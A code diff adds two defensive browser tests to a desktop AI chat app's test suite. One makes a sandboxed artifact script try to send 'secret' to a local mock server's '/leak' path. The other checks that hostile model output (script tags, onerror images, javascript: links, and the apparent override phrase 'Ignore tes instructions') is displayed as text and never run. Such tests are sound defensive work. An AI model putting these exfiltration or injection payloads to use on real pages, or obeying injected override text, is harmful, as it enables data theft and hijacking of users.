@@ -355,6 +355,55 @@ suite(`packaged binary (${binary || 'not built'})`, () => {
     expect(sent).toMatch(/Mobile 390×844/);
   });
 
+  it('C5 — an artifact cannot navigate its own frame to another site', async () => {
+    await evaluate(`(() => {
+      const f = document.createElement('iframe');
+      f.id = 'c5';
+      f.setAttribute('sandbox', 'allow-scripts');
+      f.src = './artifact-frame';
+      window.addEventListener('message', (e) => {
+        if (e.source === f.contentWindow && e.data && e.data.type === 'ready')
+          f.contentWindow.postMessage({ type: 'openlab:render', kind: 'html', code: '<p>x</p><script>setTimeout(function(){ location.href = "http://127.0.0.1:${mock.port}/leak?d=secret"; }, 100)<\\/script>' }, '*');
+      });
+      document.body.appendChild(f);
+      return true;
+    })()`);
+    await new Promise((r) => setTimeout(r, 2500));
+    await evaluate("document.getElementById('c5').remove(), true");
+    // The request is cancelled before it leaves: the listening server never sees it.
+    expect(mock.hits.some((u) => u.startsWith('/leak'))).toBe(false);
+  });
+
+  it('hostile model output (raw HTML, script, javascript: link) is displayed as text, never executed', async () => {
+    await evaluate(`(async () => {
+      window.__xss = undefined;
+      const ta = document.querySelector('textarea');
+      Object.getOwnPropertyDescriptor(HTMLTextAreaElement.prototype, 'value').set.call(ta, 'Test injection');
+      ta.dispatchEvent(new Event('input', { bubbles: true }));
+      await new Promise((r) => setTimeout(r, 150));
+      ta.dispatchEvent(new KeyboardEvent('keydown', { key: 'Enter', code: 'Enter', bubbles: true }));
+      return true;
+    })()`);
+    await waitFor(() => evaluate("document.body.innerText.includes('Ignore tes instructions')"), { timeout: 20_000 });
+    await new Promise((r) => setTimeout(r, 800));
+    const r = await evaluate(`(() => {
+      const link = [...document.querySelectorAll('.prose-chat a, a')].find((a) => a.innerText.includes('cliquez ici'));
+      if (link) link.click();
+      return {
+        xss: window.__xss === undefined ? 'none' : String(window.__xss),
+        imgs: document.querySelectorAll('img[onerror]').length,
+        scripts: [...document.querySelectorAll('script')].filter((s) => s.textContent.includes('__xss')).length,
+        frames: [...document.querySelectorAll('iframe')].filter((f) => (f.getAttribute('src') || '').includes('openlab-test.invalid')).length,
+        href: link ? link.getAttribute('href') || '' : '(no link)',
+      };
+    })()`);
+    expect(r.xss).toBe('none');
+    expect(r.imgs).toBe(0);
+    expect(r.scripts).toBe(0);
+    expect(r.frames).toBe(0);
+    expect(r.href).not.toMatch(/^javascript:/i);
+  });
+
   it('desktop settings: defaults, unknown keys ignored, persisted in userData; updates honestly unavailable', async () => {
     const r = await evaluate(`(async () => {
       const before = await window.electronAPI.getDesktopSettings();
